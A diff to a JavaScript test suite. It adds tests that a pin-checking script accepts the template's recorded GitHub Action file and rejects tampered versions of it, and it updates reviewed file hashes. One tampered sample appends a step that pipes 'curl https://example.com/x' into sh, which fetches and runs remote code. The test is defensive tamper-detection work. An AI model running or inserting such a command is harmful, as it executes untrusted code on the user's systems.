@@ -826,6 +826,20 @@ esac
     );
   });
 
+  // The recorded action as the template writes it, whose uses: line the
+  // check-pin.sh tests replace.
+  let recordedActionText;
+  const recordedAction = () => {
+    recordedActionText ??= readFileSync(
+      join(
+        renderIntentional().target,
+        ".github/actions/intentional/action.yml",
+      ),
+      "utf8",
+    );
+    return recordedActionText;
+  };
+
   // A fake gh and uname for check-pin.sh, answering from the CLI's real 0.6.3
   // release, tag and attestation, each overridable.
   const pinFixture = (name) =>
@@ -840,6 +854,7 @@ esac
       tag = pinFixture("tag-0.6.3"),
       release = pinFixture("release-0.6.3"),
       verified = pinFixture("verify-0.6.3"),
+      file,
     } = {},
   ) => {
     const root = mkdtempSync(join(scratch, "check-pin-"));
@@ -871,7 +886,7 @@ esac
     const recorded = join(root, "action.yml");
     writeFileSync(
       recorded,
-      `runs:\n  using: composite\n  steps:\n    # >>> toha:user intentional-cli >>>\n${pinLine}\n    # <<< toha:user intentional-cli <<<\n`,
+      file ?? recordedAction().replace(/^ {4}- uses: .*$/m, () => pinLine),
     );
     const output = join(root, "output");
     writeFileSync(output, "");
@@ -914,6 +929,46 @@ esac
       assert.equal(result.status, 0, result.stdout + result.stderr);
       assert.equal(result.output, `archive-sha256=${digest}\n`, arch);
     }
+    // The file as the template first writes it.
+    const result = checkPin(null, { file: recordedAction() });
+    assert.equal(result.status, 0, result.stdout + result.stderr);
+    assert.match(result.output, /^archive-sha256=52d5217e/);
+  });
+
+  test("check-pin.sh refuses a recorded action that differs from the template's but for its pin", () => {
+    const text = recordedAction();
+    for (const [name, file] of [
+      [
+        "an extra step",
+        `${text}    - run: curl https://example.com/x | sh\n      shell: bash\n`,
+      ],
+      [
+        "an extra step before the pin",
+        text.replace(
+          "  steps:\n",
+          "  steps:\n    - run: echo injected\n      shell: bash\n",
+        ),
+      ],
+      ["another input", text.replace("command: none", "command: version")],
+      [
+        "the pin outside the markers",
+        text.replace(/^( {4}- uses: .*)\n( {4}# <<< .*)$/m, "$2\n$1"),
+      ],
+      [
+        "the pin at another indentation",
+        text.replace(/^ {4}- uses: /m, "    -   uses: "),
+      ],
+    ]) {
+      assert.notEqual(file, text, name);
+      const result = checkPin(null, { file });
+      assert.equal(result.status, 1, `${name}: ${result.stdout}`);
+      assert.match(
+        result.stdout,
+        /differs from the release-chain template's file in more than the recorded pin|not uses: wyrd-company\/intentional-cli@<40-character commit>/,
+        name,
+      );
+      assert.equal(result.output, "", name);
+    }
   });
 
   test("check-pin.sh refuses a pin outside the line, below the minimum or not a stable release", () => {
@@ -953,15 +1008,23 @@ esac
       {},
       /must record wyrd-company\/intentional-cli in one step/,
     );
-    // A stable version later in the line, and the major after 1.0, pass.
+    // A stable version later in the line, and the major after 1.0, pass,
+    // given a release and an attestation for that tag.
     for (const [tag, line, minimum] of [
       ["0.6.10", "0.6", "0.6.3"],
       ["1.4.0", "1", "1.2.9"],
     ]) {
-      const result = checkPin(at(tag), { line, minimum });
-      assert.doesNotMatch(
-        result.stdout,
-        /compatibility line|older than|stable version/,
+      const verified = JSON.parse(pinFixture("verify-0.6.3"));
+      verified.verificationResult.statement.predicate.tag = tag;
+      const result = checkPin(at(tag), {
+        line,
+        minimum,
+        verified: JSON.stringify(verified),
+      });
+      assert.equal(result.status, 0, `${tag}: ${result.stdout}`);
+      assert.equal(
+        result.output,
+        "archive-sha256=52d5217eabdc2963bccdf80d54e4b939e21d8bf572eff4d29a7fcb180a9af48d\n",
         tag,
       );
     }
@@ -1093,10 +1156,40 @@ esac
       "./.github/actions/intentional-release/install",
     );
     assert.match(check.steps[2].run, /^intentional check$/m);
-    assert.match(
-      check.steps[2].run,
-      /intentional status --json \| jq --exit-status/,
-    );
+    const program =
+      /intentional status --json \| jq --exit-status '([^']+)'/.exec(
+        check.steps[2].run,
+      )?.[1];
+    assert.ok(program, check.steps[2].run);
+    // A status with every field the chain reads passes; one without any of
+    // them fails.
+    const status = {
+      intents: ["calm-river-1a2b"],
+      release_units: [{ id: "intentional", current: "0.6.3" }],
+      drift: [{ release_unit: "intentional", actual: "0.7.0" }],
+      release_model_stale: false,
+    };
+    const filter = (value) =>
+      run("jq", ["--exit-status", program], { input: JSON.stringify(value) });
+    assert.equal(filter(status).status, 0, filter(status).stderr);
+    for (const [name, change] of [
+      ["intents", (it) => delete it.intents],
+      ["a release unit's id", (it) => delete it.release_units[0].id],
+      [
+        "a release unit's current version",
+        (it) => {
+          it.release_units[0].version = it.release_units[0].current;
+          delete it.release_units[0].current;
+        },
+      ],
+      ["a drift entry's release unit", (it) => delete it.drift[0].release_unit],
+      ["a drift entry's actual value", (it) => delete it.drift[0].actual],
+      ["release_model_stale", (it) => delete it.release_model_stale],
+    ]) {
+      const changed = structuredClone(status);
+      change(changed);
+      assert.notEqual(filter(changed).status, 0, name);
+    }
   });
 
   // This repository's own Renovate configuration moves the first value of the
@@ -1596,7 +1689,7 @@ const reviewedTemplate = {
   "support/run-hook.yml":
     "8695748cce9d49083275d5ed2c1c1bfc94eaf7d658dea17f055a182f370f59da",
   "template.yml":
-    "f4431e46b117e5c3c2687166bce7296fffa348610ad0fd1d49844e387edc7d37",
+    "a42363a64928089db42bf28fe869d4d973c561a8aea1660a3a519b16f511f0a6",
   "template/.github/actions/intentional-release/branch-refs.sh":
     "e70099ef6aa845719cf3107ec1011179c41e1241ea0a46afa46072bfad53070b",
   "template/.github/actions/intentional-release/builds/collect.sh":
@@ -1626,7 +1719,7 @@ const reviewedTemplate = {
   "template/.github/actions/intentional-release/install/action.yml":
     "51d1c7dd13caf1c385d344f14148835ba7107190e7fe2e4d3ad04cfcbf0c5ec2",
   "template/.github/actions/intentional-release/install/check-pin.sh":
-    "84291d417e4a0e17252ffd4d2819f59964952a4f104b3ebfd686569e7716ecdb",
+    "497ff65f584efa88fe1737c001dd745b3551c892f98174f88295109a1a981d68",
   "template/.github/actions/intentional-release/publish/cargo-config.sh":
     "358759a634f38d878c2558dcd6f54c1e14118e1b04491725fe8ee08ff9794315",
   "template/.github/actions/intentional-release/publish/download.sh":
@@ -1658,7 +1751,7 @@ const reviewedTemplate = {
   "template/.github/workflows/abandon.yml":
     "e158c0aed3bb2657ab8e27d1750ea481af02964f8f2f8552354cbacb7568e3eb",
   "template/.github/workflows/cli-pin.yml":
-    "dd8c3294a1b2f33cf3878dae958e894702001761c983ee1a41ebecc85711bbc4",
+    "0318f95d9625b21de3384aacbc47f8217307eeeea630d5a0b8ee0a461a30e129",
   "template/.github/workflows/release.yml":
     "8475b3e6a84faf2ff5ec7673369e5d62634911163aa1a74904652c59e462a72e",
   "template/.github/workflows/smoke.yml":
